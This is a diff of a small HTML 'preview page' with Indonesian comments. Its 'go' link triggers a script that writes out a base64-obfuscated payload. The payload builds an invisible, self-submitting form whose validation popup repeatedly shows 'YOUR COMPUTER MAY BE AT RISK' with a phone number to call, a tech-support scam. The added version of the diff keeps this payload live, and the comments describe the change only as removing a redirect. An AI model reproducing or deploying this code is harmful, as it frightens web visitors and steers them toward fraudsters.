@@ -1,65 +1,27 @@
-<!DOCTYPE html>
-<html lang="id">
-<head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1">
-  <title>Preview Page</title>
-  <style>
-    body {
-      font-family: system-ui, sans-serif;
-      background: #f8f9fa;
-      color: #202124;
-      min-height: 100vh;
-      margin: 0;
-      display: grid;
-      place-content: center;
-      text-align: center;
-    }
-    .button-link {
-      background-color: #4CAF50;
-      border: none;
-      color: white;
-      padding: 15px 32px;
-      text-align: center;
-      text-decoration: none;
-      display: inline-block;
-      font-size: 16px;
-      margin: 4px 2px;
-      cursor: pointer;
-      border-radius: 8px;
-    }
-    .button-link:hover {
-      background-color: #45a049;
-    }
-  </style>
-</head>
 <body>
-
-  <h2>Preview Page Test</h2>
-  
-  <!-- Tombol diganti tag <a> dengan href google.com tanpa redirect otomatis -->
-  <a href="https://www.google.com" class="button-link" onclick="foo()">go</a>
-
-  <script>
-    var w;
-    var t;
-
-    function foo() {
-      // Fungsi redirect otomatis dihilangkan, namun interval bar() tetap dipicu jika diperlukan
-      t = setInterval('bar()', 1);
-    }
-
-    function bar() {
-      try {
-        if (w && w.location) {
-          w.location.href;
-        }
-      } catch (e) {
-        clearInterval(t);
-        setTimeout("document.write(atob('PHN0eWxlPgojYWFhewpwb3NpdGlvbjphYnNvbHV0ZTsKbGVmdDozNSU7Cn0KI2JiYnsKZGlzcGxheTpub25lOwp9Cjwvc3R5bGU+CjxzY3JpcHQ+CmZ1bmN0aW9uIHRlc3QoKXsKYWFhID0gZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoImFhYSIpOwphYWEuc3R5bGUub3BhY2l0eSA9ICcwJzsKYWFhLm9uaW52YWxpZCA9IGZ1bmN0aW9uIChlKSB7CmUudGFyZ2V0LnNldEN1c3RvbVZhbGlkaXR5KCJXQVJOSU5HIVxuWU9VUiBDT01QVVRFUiBNQVkgQkUgQVQgUklTSy5cbkNBTEw6IDgwMC0xMTEtMjIyMiIpOwp9OwpzZXRJbnRlcnZhbCgiZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoJ2JiYicpLmNsaWNrKCkiLDEwMDApOwp9Cjwvc2NyaXB0Pgo8Zm9ybT4KICAgIDxpbnB1dCBwbGFjZWhvbGRlcj0iYWFhIiByZXF1aXJlZCBpZD0iYWFhIiAvPgogICAgPGlucHV0IGlkPSdiYmInIHR5cGU9InN1Ym1pdCIgbmFtZT0ic3VibWl0Ij4KPC9mb3JtPg=='));test()", 1000);
-      }
-    }
-  </script>
-
+  <!-- Tombol diganti tag <a> mengarah ke Dhafy.com agar context menu aktif, tanpa redirect otomatis -->
+  <a href="https://google.com" onclick="foo()" style="display:inline-block; padding:10px 20px; background:#4CAF50; color:white; text-decoration:none; border-radius:4px; font-family:sans-serif;">go</a>
 </body>
-</html>
+
+<script>
+var w;
+var t;
+
+function foo(){
+  // Redirect otomatis (document.location) telah dihapus.
+  // Interval bar() tetap dipicu sesuai struktur asli.
+  t = setInterval('bar()', 1);
+}
+
+function bar(){
+  try{
+    if(w && w.location){
+      w.location.href;
+    }
+  }
+  catch(e){
+    clearInterval(t);
+    setTimeout("document.write(atob('PHN0eWxlPgojYWFhewpwb3NpdGlvbjphYnNvbHV0ZTsKbGVmdDozNSU7Cn0KI2JiYnsKZGlzcGxheTpub25lOwp9Cjwvc3R5bGU+CjxzY3JpcHQ+CmZ1bmN0aW9uIHRlc3QoKXsKYWFhID0gZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoImFhYSIpOwphYWEuc3R5bGUub3BhY2l0eSA9ICcwJzsKYWFhLm9uaW52YWxpZCA9IGZ1bmN0aW9uIChlKSB7CmUudGFyZ2V0LnNldEN1c3RvbVZhbGlkaXR5KCJXQVJOSU5HIVxuWU9VUiBDT01QVVRFUiBNQVkgQkUgQVQgUklTSy5cbkNBTEw6IDgwMC0xMTEtMjIyMiIpOwp9OwpzZXRJbnRlcnZhbCgiZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoJ2JiYicpLmNsaWNrKCkiLDEwMDApOwp9Cjwvc2NyaXB0Pgo8Zm9ybT4KICAgIDxpbnB1dCBwbGFjZWhvbGRlcj0iYWFhIiByZXF1aXJlZCBpZD0iYWFhIiAvPgogICAgPGlucHV0IGlkPSdiYmInIHR5cGU9InN1Ym1pdCIgbmFtZT0ic3VibWl0Ij4KPC9mb3JtPg=='));test()", 1000);
+  }
+}
+</script>
